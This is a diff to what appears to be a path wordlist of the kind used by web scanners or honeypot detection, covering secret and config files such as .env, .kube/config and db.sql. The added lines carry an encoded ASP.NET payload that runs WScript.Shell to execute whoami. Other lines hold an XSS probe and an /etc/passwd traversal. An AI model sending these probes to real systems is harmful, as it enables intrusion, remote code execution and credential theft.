@@ -35,8 +35,8 @@ wp-config.php
 public/.env
 src/.env
 web/.env
-frontend/.env
 _profiler/phpinfo
+frontend/.env
 server/.env
 mcp
 admin/.env
@@ -79,10 +79,10 @@ database.yml
 dev/.env
 settings/.env
 db.sql
+*
 login
 v1/.env
 v2/.env
-*
 .env.json
 .kube/config
 geoserver/web/
@@ -1592,8 +1592,11 @@ $(pwd)/.env.production
 %2f.env.production
 %3Cinvalid%3Ehello.html
 %3Cscript%3Ealert%281%29%3C/script%3E.html
+%E2%80%9D%20%EF%BC%8C%EF%BC%91%EF%BC%89%E2%80%A8Shared%20Sub%20New%EF%BC%88%EF%BC%89%E2%80%A8HttpContext.Current.Response.Write%EF%BC%88%EF%BC%82PWN%EF%BC%82%EF%BC%8B%EF%BC%82ED-%EF%BC%82%EF%BC%8BCreateObject%EF%BC%88%EF%BC%82WScript.Shell%EF%BC%82%EF%BC%89.Exec%EF%BC%88%EF%BC%82whoami%EF%BC%82%EF%BC%89.StdOut.ReadAll%EF%BC%89%E2%80%A8End%20Sub%E2%80%A8%27/.../Default.aspx
+%E2%80%9D%20%EF%BC%8C%EF%BC%91%EF%BC%89%E2%80%A8Shared%20Sub%20New%EF%BC%88%EF%BC%89%E2%80%A8HttpContext.Current.Response.Write%EF%BC%88%EF%BC%82PWN%EF%BC%82%EF%BC%8B%EF%BC%82ED-%EF%BC%82%EF%BC%8BCreateObject%EF%BC%88%EF%BC%82WScript.Shell%EF%BC%82%EF%BC%89.Exec%EF%BC%88%EF%BC%82whoami%EF%BC%82%EF%BC%89.StdOut.ReadAll%EF%BC%89%E2%80%A8End%20Sub%E2%80%A8%27/Default.aspx
 %c0
 %u002f/.env
+(S(%E2%80%9D%20%EF%BC%8C%EF%BC%91%EF%BC%89%E2%80%A8Shared%20Sub%20New%EF%BC%88%EF%BC%89%E2%80%A8HttpContext.Current.Response.Write%EF%BC%88%EF%BC%82PWN%EF%BC%82%EF%BC%8B%EF%BC%82ED-%EF%BC%82%EF%BC%8BCreateObject%EF%BC%88%EF%BC%82WScript.Shell%EF%BC%82%EF%BC%89.Exec%EF%BC%88%EF%BC%82whoami%EF%BC%82%EF%BC%89.StdOut.ReadAll%EF%BC%89%E2%80%A8End%20Sub%E2%80%A8%27))/.../Default.aspx
 ../../../../etc/passwd
 .aider.conf.yml
 .amazonq/mcp.json
